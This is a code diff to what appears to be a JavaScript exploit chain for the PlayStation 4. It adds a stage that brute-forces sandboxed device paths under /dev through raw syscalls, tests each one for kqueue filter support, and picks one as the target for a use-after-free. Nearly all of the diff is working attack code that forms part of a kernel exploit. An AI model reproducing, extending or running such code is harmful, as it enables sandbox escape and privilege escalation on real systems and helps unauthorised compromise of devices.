@@ -1270,6 +1270,127 @@ async function attempt(ctx, opts) {
         }
         sc(S.close, cfd2);
       }
+
+      // --- 5. DEVFS BRUTE-FORCE: enumerate accessible devices in the sandbox ---
+      if (!_kqDevice) {
+        say("[devfs-enum] named candidates exhausted — brute-forcing sandbox devfs ...");
+
+        // helper: try open read-only then read-write
+        const tryOpen = function (path) {
+          const a = cstr(path);
+          let fd = sc(S.open, a.at, 0).i32;        // O_RDONLY
+          if (fd < 0) fd = sc(S.open, a.at, 2).i32; // O_RDWR
+          return fd;
+        };
+
+        // base device names — every kernel driver name from the cdevsw dump,
+        // plus common FreeBSD pseudo-devices and PS4 naming patterns
+        const bases = [
+          // already-tested devices are skipped below via dedup
+          "dipsw","dipsw_dev","dipsw_dbg","dipsw_data",
+          "notification","notify","event","eventlog","sdk_eventlog",
+          "null","zero","random","urandom","entropy","prng",
+          "console","tty","ttyu","ptmx","pts","nmdm",
+          "dce","hdmi","camera","gc","gpu","compute","display",
+          "dmem","ajm","apm","rng","bpf","tap","tun","pflog","pf",
+          "hmd_cmd","hmd_snsr","hmd","morpheus",
+          "icc","icc_power","icc_configuration","icc_thermal",
+          "icc_indicator","icc_fan","icc_device_power","icc_sc_config",
+          "sbl_srv","sbl","mbus_kmod","mbus","mbus_av",
+          "uart","uart_icc","nvhost","nvhost-ctrl","nvhost-gpu",
+          "syscon","acpi","pfskey","srtc","rtc","watchdog","wdt",
+          "bluetooth","bluetooth_hid","bt","btdev",
+          "notification_server","aout","mixer","dsp","audio","voice",
+          "mic","headset","speaker","bell","buzzer",
+          "cd","av_control","avctrl","av",
+          "zlib","luke","ctrlp","ctrlp_sync",
+          "auditpipe","audit","evtr","mpath","cayman",
+          "devact","gbase","dbggc","devctl",
+          "pltauth","driveauth","npdrm","authmgr","vtrm",
+          "idata","dngl","qafutkn","lvp_config","rnps",
+          "sshot","pfsctldev","gsched_is","diag","uvd","vce",
+          "scanin","spk","lvd","bd_sched","hid",
+          "pup_update","s3da","bluetooth_hid","devstat",
+          "crypto","mem","kmem","io",
+          "log","klog","stderr","stdin","stdout",
+          "usb","uhid","ugen","ucom",
+          "da","ada","pass","ctl","cam","sg",
+          "led","power","eject","thermal","fan","temp",
+          "pad","ds4","ds","controller","motion","touchpad","lightbar",
+          "net","eth","wlan","wifi",
+          "sflash","emmc","hdd","nand","nor","flash",
+          "spi","i2c","smbus",
+          "cuse","fuse","md","mdctl","vt",
+          "debug","trace","dtrace",
+          "sbram","xoram","sram",
+          "ksyms","osreldate","module",
+          "cdev","xpt","ata",
+          "sce_dipsw","sce_notify","sce_event","sce_camera",
+          "sce_pad","sce_audio","sce_video","sce_gpu","sce_usb",
+          "sce_hid","sce_net","sce_bt","sce_hdmi","sce_display",
+          "SCE_dipsw","SCE_notify","SCE_event","SCE_camera",
+        ];
+
+        // build paths: /dev/name and /dev/name0 .. /dev/name9
+        const enumPaths = [];
+        for (let bi = 0; bi < bases.length; bi++) {
+          enumPaths.push("/dev/" + bases[bi]);
+          for (let ni = 0; ni <= 9; ni++)
+            enumPaths.push("/dev/" + bases[bi] + ni);
+        }
+        // /dev/fd/N pseudo-fs
+        for (let fdi = 0; fdi <= 15; fdi++)
+          enumPaths.push("/dev/fd/" + fdi);
+
+        // dedup against kqCandidates already tested
+        const tested = {};
+        for (let ti = 0; ti < kqCandidates.length; ti++) tested[kqCandidates[ti]] = 1;
+        const toTest = [];
+        for (let ui = 0; ui < enumPaths.length; ui++) {
+          if (!tested[enumPaths[ui]]) { toTest.push(enumPaths[ui]); tested[enumPaths[ui]] = 1; }
+        }
+
+        say("[devfs-enum] testing " + toTest.length + " device paths ...");
+
+        const found = [];
+        const foundKq = [];
+
+        for (let ei = 0; ei < toTest.length; ei++) {
+          const ep = toTest[ei];
+          const efd = tryOpen(ep);
+          if (efd < 0) continue;
+
+          found.push(ep);
+          const ekr = kqTest(efd, 0xFFFF);  // EVFILT_READ
+          const ekw = kqTest(efd, 0xFFFE);  // EVFILT_WRITE
+          const ek = (ekr === 0 ? "RD=OK" : "RD=NO") + " " + (ekw === 0 ? "WR=OK" : "WR=NO");
+
+          if (ekr === 0 || ekw === 0) {
+            foundKq.push(ep);
+            const mx = [];
+            for (let mi = 0; mi < 4; mi++) {
+              const mf = tryOpen(ep);
+              if (mf >= 0) mx.push(mf); else break;
+            }
+            say("[devfs-enum] " + ep + " " + ek + " multi=" + (mx.length + 1) + " *** HIT ***");
+            for (let mi = 0; mi < mx.length; mi++) sc(S.close, mx[mi]);
+            if (!_kqDevice && ekr === 0 && mx.length >= 1) {
+              _kqDevice = ep;
+              say("[devfs-enum] >>> selected " + ep + " as UAF device");
+            }
+          } else {
+            say("[devfs-enum] " + ep + " " + ek);
+          }
+          sc(S.close, efd);
+        }
+
+        say("[devfs-enum] result: " + toTest.length + " tested, "
+            + found.length + " accessible, " + foundKq.length + " with kqfilter");
+        if (found.length > 0)
+          say("[devfs-enum] all accessible: " + found.join(", "));
+        else
+          say("[devfs-enum] NO additional devices accessible from sandbox");
+      }
     }
 
     say("[preflight] dipsw clone=" + (cloneOk ? "ok" : ("REFUSED errno=" + host().errno()))
